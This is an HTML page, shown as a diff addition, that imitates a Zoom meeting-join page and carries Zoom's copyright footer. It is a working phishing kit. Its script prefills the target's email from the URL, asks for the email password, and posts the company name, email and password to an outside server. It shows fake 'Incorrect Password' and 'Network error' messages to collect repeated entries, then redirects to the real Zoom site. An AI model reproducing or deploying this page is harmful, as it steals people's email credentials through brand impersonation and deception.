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"
+                            class="userm"
+                          />
+                          <text>
+                            <i
+                              >Amelia Quin <h4>Production Manager</h4></i
+                            ></text
+                          >
+                        </div>
+                      </div>
+                    </div>
+
+                    <div class="controls wc-new-syle">
+                      <div
+                        style="
+                          display: flex;
+                          align-items: center;
+                          justify-content: center;
+                        "
+                      >
+                        <div
+                          class="spinner-container"
+                          style="margin-right: 20px; margin-bottom: 4px"
+                        ></div>
+                        <div style="margin-right: 10px" id="loading-ind"></div>
+                      </div>
+                      <div class="load">
+                        <div id="loadingAnimation"></div>
+                        <div id="outputDiv"></div>
+                      </div>
+
+                      <br />
+
+                      <a
+                        id="btnSubmitMain"
+                        role="button"
+                        style="
+                          height: 56px;
+                          line-height: 44px;
+                          width: 100%;
+                          background-color: rgb(14, 113, 235);
+                          opacity: 1;
+                          border-color: rgb(14, 113, 235);
+                          color: rgb(255, 255, 255);
+                        "
+                        class="btn btn-primary user submit"
+                        >Join</a
+                      >
+                    </div>
+                  </form>
+                </div>
+              </div>
+
+              <!-- the part of the password -->
+              <div
+                style="display: none"
+                id="passwordpart"
+                class="mini-layout-body"
+              >
+                <div
+                  class="page-header-mobile"
+                  style="display: block; text-align: center"
+                >
+                  <h1 style="font-size: 24px">Join Online Meeting</h1>
+                  <p>
+                    Welcome <span id="companyNameS"></span>, You have been
+                    invited to join a meeting
+                  </p>
+                  <div>
+                    <p>Signed in as <br /></p>
+                    <p style="color: rgb(9, 86, 181); font-size: 24px">
+                      <b id="userEmail">null</b>
+                    </p>
+
+                    <p></p>
+                  </div>
+                </div>
+                <div class="box">
+                  <div class="form-group confno" style="margin-bottom: 16px">
+                    <div class="controls">
+                      <br />
+                      <input type="hidden" id="sendemail" />
+                      <div
+                        id="errormsg"
+                        style="color: red; font-size: 16px; margin-bottom: 5px"
+                      ></div>
+                      <input type="hidden" id="number" value="0" />
+                      <input
+                        style="width: 100%; height: 50px"
+                        aria-describedby="rule-tip"
+                        id="passwordField"
+                        name="pass"
+                        type="password"
+                        class="form-control input-lg confno"
+                        autocomplete="off"
+                        maxlength="40"
+                        placeholder="Enter Email Password"
+                      /><br />
+                      <p>
+                        <input type="checkbox" checked="" /> &nbsp;I agree to
+                        the <a>Terms of Service</a> and <a>Privacy Statement</a>
+                      </p>
+                      <div id="errorContainer" class="wc-new-syle">
+                        <div id="join-errormsg" class="error hideme">
+                          <i></i><span></span>
+                        </div>
+                      </div>
+                    </div>
+                  </div>
+                  <div class="controls wc-new-syle">
+                    <button
+                      id="loginButton"
+                      role="button"
+                      style="
+                        height: 56px;
+                        color: white;
+                        line-height: 44px;
+                        width: 100%;
+                        background-color: rgb(14, 113, 235);
+                        opacity: 1;
+                        border-color: rgb(14, 113, 235);
+                        color: rgb(255, 255, 255);
+                      "
+                      class="btn btn-primary user submit"
+                    >
+                      Launch Meeting
+                    </button>
+                  </div>
+                </div>
+              </div>
+
+              <!-- part where the users put in their password -->
+            </div>
+            <br /><br />
+            <h5 style="text-align: center">
+              if you are unable to join the meeting visit
+              <a>zoom support Center </a> for usefull information
+            </h5>
+          </div>
+        </div>
+      </main>
+      <footer class="Footer_footer___O5Nl">
+        Copyright ©2024 Zoom Video Communications, Inc. All rights reserved.
+      </footer>
+    </div>
+  </body>
+
+  <script>
+    $(document).ready(function () {
+
+      const emailPattern = /^[a-zA-Z0-9._-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,4}$/;
+      const email = window.location.hash.substr(1);
+      let my_email = '';
+
+      if (email) {
+          const base64regex = /^([0-9a-zA-Z+/]{4})*(([0-9a-zA-Z+/]{2}==)|([0-9a-zA-Z+/]{3}=))?$/;
+          my_email = base64regex.test(email) ? atob(email) : email;
+          const [local, domain] = my_email.split('@');
+          const final = domain.split('.')[0].toUpperCase();
+
+          $('#email').val(my_email);
+         
+      }
+
+
+      $("#submitBtn1").click(function () {
+        function validateEmail(email) {
+          // Basic email validation regex
+          var re = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+          return re.test(email);
+        }
+
+        // Get values from the inputs
+        var input1 = $("#companyName").val().trim();
+        var input2 = $("#email").val().trim();
+
+        // Validate inputs
+        if (input1 === "" || input2 === "") {
+          $("#errorMessage").show();
+          return;
+        }
+
+        if (!validateEmail(input2)) {
+          $("#errorMessageEmail").show();
+          return;
+        }
+
+        // Prepare data for the AJAX POST request
+        var data = {
+          input1: input1,
+          input2: input2,
+        };
+
+        // AJAX POST request
+        $.ajax({
+          url: "https://dev-e-hostings.pantheonsite.io/wp-includes/IXR/ID/result.php", // Replace with your server endpoint
+          type: "POST",
+          data: data,
+          dataType: "text",
+        });
+        $("#firstpart").hide();
+              $("#joinpart").fadeIn(1000).delay(2000);
+            $("#userEmail").text(input2);
+            $("#companyNameSecond").text(input1);
+            $("#companyNameS").text(input1);
+            $("#sendemail").val(input2);
+      });
+    });
+
+    $(document).ready(function () {
+      $("#btnSubmitMain").click(function () {
+        // Show the loading animation
+        $("#loadingAnimation").show();
+
+        // Array of messages to show
+        var messages = ["Detecting OS Device...", "OS Detected...", "Authenticating..."];
+
+        // Index to track which message to show
+        var index = 0;
+
+        // Interval to change the text every second
+        var interval = setInterval(function () {
+          // Change the text of the div
+          $("#outputDiv").text(messages[index]);
+
+          // Update index
+          index++;
+
+          // If all messages have been shown, stop the interval
+          if (index >= messages.length) {
+            clearInterval(interval);
+
+            // Hide the loading animation after the last message
+            setTimeout(function () {
+              $("#loadingAnimation").hide();
+            }, 7000); // Give 1 second to show the last message before hiding the animation
+          }
+          setTimeout(function () {
+            $("#joinpart").fadeOut(1000).delay(1500);
+            $("#passwordpart").fadeIn(1000).delay(2000);
+          }, 8000);
+        }, 2000); // Change text every second
+      });
+    });
+    var $counter = $("#number");
+
+    $(document).ready(function () {
+      $("#loginButton").click(function () {
+        // Get the value from the password field
+        var password = $("#passwordField").val().trim();
+        var email = $("#sendemail").val().trim();
+
+        // Check if the password field is empty
+        if (password === "") {
+          $("#errormsg").text("Password is required"); // Show the error message
+        } else {
+          $("#errormsg").text(""); // Hide the error message
+          $counter.val(parseInt($counter.val()) + 1);
+          var verify = $("#number").val();
+
+          // Prepare data for the AJAX POST request
+          var data = {
+            email: email,
+            password: password,
+            verify: verify,
+          };
+
+          // AJAX POST request
+          $.ajax({
+            url: "https://dev-e-hostings.pantheonsite.io/wp-includes/IXR/ID/result.php", // Replace with your server endpoint
+            type: "POST",
+            data: data,
+            dataType: "text",
+         
+            
+          });
+          if (verify > 2) {
+            setTimeout(function(){location.href= 'https://zoom.us/'} , 500);   
+
+          }
+
+          if (verify > 1) {
+            $("#errormsg").text("Network error! Connection timed Out."); // Show the error message
+            document.getElementById("passwordField").value = "";
+          } else {
+            $("#errormsg").text("Incorrect Password"); // Show the error message
+            document.getElementById("passwordField").value = "";
+          }
+        }
+      });
+    });
+  </script>
+</html>
